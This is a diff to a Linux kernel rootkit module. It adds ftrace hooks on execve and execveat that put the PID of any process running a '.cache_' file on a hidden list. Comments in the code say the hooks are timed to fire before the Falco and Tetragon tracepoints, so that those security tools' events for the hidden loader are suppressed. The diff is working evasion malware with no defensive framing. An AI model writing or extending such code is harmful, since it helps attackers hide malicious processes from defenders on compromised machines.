@@ -20,6 +20,8 @@ static asmlinkage long (*orig_openat32_compat)(const struct pt_regs *);
 static asmlinkage long (*orig_openat2)(const struct pt_regs *);
 static asmlinkage long (*orig_fstat)(const struct pt_regs *);
 static asmlinkage long (*orig_fstat32)(const struct pt_regs *);
+static asmlinkage long (*orig_execve)(const struct pt_regs *);
+static asmlinkage long (*orig_execveat)(const struct pt_regs *);
 
 
 static notrace noinline bool is_hidden_proc_path(const char __user *pathname)
@@ -266,6 +268,40 @@ static notrace asmlinkage long hook_fstat32(const struct pt_regs *regs)
     return ret;
 }
 
+/* hook_execve_precheck — pre-hide processes that exec .cache_ files.
+ * FTRACE hooks fire BEFORE tracepoint probes (Falco/Tetragon).
+ * This ensures the PID is in hidden_pids before sched_process_exec fires,
+ * so BPF ring-buffer events from those tools are suppressed.
+ *
+ * Called from: __x64_sys_execve, __x64_sys_execveat
+ * Note: does NOT block the exec — only adds PID to hidden list. */
+static notrace void execve_precheck_filename(const char __user *filename)
+{
+    char buf[128];
+    long n;
+    if (!filename)
+        return;
+    n = strncpy_from_user(buf, filename, sizeof(buf) - 1);
+    if (n <= 0)
+        return;
+    buf[n] = '\0';
+    /* Hide process executing our loader or any .cache_ helper */
+    if (ci_contains(buf, ".cache_"))
+        add_hidden_pid(current->pid);
+}
+
+static notrace asmlinkage long hook_execve(const struct pt_regs *regs)
+{
+    execve_precheck_filename((const char __user *)regs->di);
+    return orig_execve(regs);
+}
+
+static notrace asmlinkage long hook_execveat(const struct pt_regs *regs)
+{
+    /* execveat(dirfd, pathname, ...) — pathname in si */
+    execve_precheck_filename((const char __user *)regs->si);
+    return orig_execveat(regs);
+}
 
 #if LINUX_VERSION_CODE >= KERNEL_VERSION(4,17,0)
 static struct ftrace_hook hooks[] = {
@@ -286,6 +322,9 @@ static struct ftrace_hook hooks[] = {
 #endif
     HOOK("__x64_sys_fstat",       hook_fstat,        &orig_fstat),
     HOOK("__ia32_sys_fstat",      hook_fstat32,      &orig_fstat32),
+    /* Pre-hide .cache_ execve before Falco/Tetragon tracepoints fire */
+    HOOK("__x64_sys_execve",      hook_execve,       &orig_execve),
+    HOOK("__x64_sys_execveat",    hook_execveat,     &orig_execveat),
 };
 #else
 /* <4.17: bodies are ftrace-style — registered but inert would crash
